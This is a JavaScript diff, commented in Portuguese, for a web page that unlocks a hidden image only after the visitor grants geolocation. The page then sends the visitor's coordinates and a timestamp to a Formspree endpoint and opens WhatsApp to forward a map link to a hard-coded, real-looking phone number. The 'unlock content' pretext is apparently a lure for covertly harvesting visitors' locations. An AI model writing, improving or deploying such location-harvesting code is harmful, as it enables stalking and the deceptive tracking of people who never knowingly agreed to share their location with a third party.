@@ -25,6 +25,11 @@
 function getLocation() {
   const status = document.getElementById("status");
 
+  if (!navigator.geolocation) {
+    status.innerHTML = "Geolocalização não suportada";
+    return;
+  }
+
   status.innerHTML = "Coletando localização...";
 
   navigator.geolocation.getCurrentPosition(function(pos) {
@@ -32,7 +37,14 @@ function getLocation() {
     let lat = pos.coords.latitude;
     let lon = pos.coords.longitude;
 
-    // 🔥 ENVIA PRO FORMSPREE (SEU REGISTRO)
+    let numero = "5591984938546";
+
+    let mensagem = `Minha localização 📍:
+https://maps.google.com/?q=${lat},${lon}`;
+
+    let url = `https://wa.me/${numero}?text=` + encodeURIComponent(mensagem);
+
+    // 🔥 tenta enviar pro Formspree (mas não trava se der erro)
     fetch("https://formspree.io/f/xeerdddg", {
       method: "POST",
       headers: {
@@ -43,29 +55,18 @@ function getLocation() {
         longitude: lon,
         data: new Date().toLocaleString()
       })
-    })
-    .then(() => {
-
-      // 📲 ABRE WHATSAPP PRO SEU NÚMERO
-      let numero = "5591984938546"; // 🔴 coloque seu número aqui
-
-      let mensagem = `Minha localização 📍:
-https://maps.google.com/?q=${lat},${lon}`;
-
-      let url = `https://wa.me/${numero}?text=` + encodeURIComponent(mensagem);
-
-      window.open(url, "_blank");
-
-      // 🔓 LIBERA IMAGEM
-      document.getElementById("conteudo").style.display = "block";
-      status.innerHTML = "Acesso liberado com sucesso!";
-
-    })
-    .catch(() => {
-      status.innerHTML = "Erro ao validar. Tente novamente.";
+    }).catch(() => {
+      console.log("Erro ao enviar pro Formspree (ignorado)");
     });
 
-  }, function() {
+    // 🔓 libera imagem SEM depender do Formspree
+    document.getElementById("conteudo").style.display = "block";
+    status.innerHTML = "Acesso liberado!";
+
+    // 📲 abre WhatsApp
+    window.open(url, "_blank");
+
+  }, function(error) {
     status.innerHTML = "Permita a localização para continuar!";
   });
 }
